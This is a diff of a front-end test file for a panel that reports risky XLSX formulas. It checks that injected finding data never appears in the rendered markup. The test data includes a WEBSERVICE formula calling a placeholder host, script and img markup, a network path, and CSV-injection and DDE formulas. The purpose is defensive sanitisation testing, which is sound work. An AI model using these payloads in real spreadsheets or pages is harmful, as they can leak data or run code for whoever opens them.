@@ -27,6 +27,9 @@ describe('XLSX formula security report', () => {
 		expect(screen.queryByRole('status')).toBeNull();
 		expect(screen.queryByRole('list')).toBeNull();
 
+		await rerender({ report: Object.create({ findings: [] }) as Report });
+		expect(screen.getByRole('alert')).toHaveTextContent(/unavailable/i);
+		expect(screen.queryByRole('status')).toBeNull();
 		await rerender({ report: { findings: [] } });
 		expect(screen.getByRole('status')).toHaveTextContent('The scan reported no risks.');
 		expect(screen.queryByRole('alert')).toBeNull();
@@ -80,14 +83,14 @@ describe('XLSX formula security report', () => {
 		const payload = 'sensitive-marker';
 		const formula = '=WEBSERVICE("https://example.invalid/' + payload + '")';
 		const markup = '<script>' + payload + '</script><img src="x">';
-		const unsafe = [
+		const injected = [
 			{ ...web, formula, summary: markup },
 			{ risk: 'ExternalReference', source: pivot, functionName: 'CUBE' + markup },
 			{ risk: 'NetworkPath', source: cell, path: '//' + payload },
 			{ risk: 'CsvInjection', source: cell, formula: '+' + payload },
 			{ risk: 'Dde', source: cell, formula: '=service|topic!' + payload }
 		] as const;
-		const { container } = render(Panel, { report: { findings: unsafe } });
+		const { container } = render(Panel, { report: { findings: injected } });
 		expect(findings()).toHaveLength(5);
 		expect(findings()[1]).toHaveTextContent('Target hidden');
 		expect(container.innerHTML).not.toMatch(/sensitive-marker|example\.invalid|script>|&lt;script|service\|topic|CUBE/);
